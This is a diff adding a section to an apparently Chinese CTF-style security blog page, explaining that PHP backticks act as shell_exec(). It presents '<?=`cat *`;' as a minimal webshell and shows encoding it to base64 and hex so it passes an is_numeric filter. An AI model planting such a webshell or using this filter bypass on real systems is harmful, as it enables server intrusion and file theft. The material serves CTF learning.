@@ -677,6 +677,42 @@
 </tr>
 </tbody></table>
 <p><strong>核心心法：</strong> 不要只想着”绕过过滤”，要思考”我还能用什么”。当字母和数字都被封了，Shell 本身的功能（算术展开、通配符、变量展开）可能就是你需要的新工具。</p>
+<hr>
+<h2 id="九、反引号-shell-exec"><a href="#九、反引号-shell-exec" class="headerlink" title="九、反引号 ` &#x3D; shell_exec()"></a>九、反引号 <code>`</code> &#x3D; shell_exec()</h2><p>PHP 中反引号 <strong><code>`cmd`</code></strong> 等价于 <strong><code>shell_exec(&quot;cmd&quot;)</code></strong>：</p>
+<table>
+<thead>
+<tr>
+<th>写法</th>
+<th>等价于</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>`cat *`</code></td>
+<td><code>shell_exec(&quot;cat *&quot;)</code></td>
+<td><strong>返回</strong>命令完整输出</td>
+</tr>
+<tr>
+<td><code>system(&quot;cat *&quot;)</code></td>
+<td>—</td>
+<td><strong>直接输出</strong>，返回最后一行</td>
+</tr>
+</tbody></table>
+<h3 id="反引号-vs-system"><a href="#反引号-vs-system" class="headerlink" title="反引号 vs system()"></a>反引号 vs system()</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$out</span> = `cat *`;     <span class="comment">// $out = 命令全部输出</span></span><br><span class="line"><span class="title function_ invoke__">system</span>(<span class="string">&quot;cat *&quot;</span>);     <span class="comment">// 直接打印到页面，返回值是最后一行</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="配合短标签"><a href="#配合短标签" class="headerlink" title="配合短标签 &lt;?=`...`;"></a>配合短标签 <code>&lt;?=`...`;</code></h3><p><code>&lt;?=`cat *`;</code> 是最短 webshell 之一：</p>
+<ul>
+<li><code>&lt;?=</code> &#x3D; <code>&lt;?php echo</code></li>
+<li><code>`cat *`</code> &#x3D; <code>shell_exec(&quot;cat *&quot;)</code></li>
+<li><code>;</code> 收尾</li>
+</ul>
+<p>常用于 <code>call_user_func</code> 或 <code>assert</code> 等需要构造 payload 的场景（反引号让命令执行结果作为表达式值返回）。</p>
+<h3 id="在-CTF-中的应用"><a href="#在-CTF-中的应用" class="headerlink" title="在 CTF 中的应用"></a>在 CTF 中的应用</h3><p>当需要通过 <code>call_user_func</code> 或数字限制时，反引号命令的 base64 → hex 可能恰好只含 <code>0-9</code> 和 <code>e</code>，从而绕过 <code>is_numeric</code> 检查：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?=</span>`cat *`;                    <span class="comment">// PHP 源码</span></span><br><span class="line">base64: PD89YGNhdCAqYDs       <span class="comment">// 去掉 = 填充</span></span><br><span class="line">hex:    <span class="number">5044383959474e6864434171594473</span>  <span class="comment">// 只有数字和 e</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>注意：没有反引号的 <code>&lt;?=cat *;</code> 只是输出字符串 “cat *;”，不是执行命令！</p>
+</blockquote>
 
         </div>
 
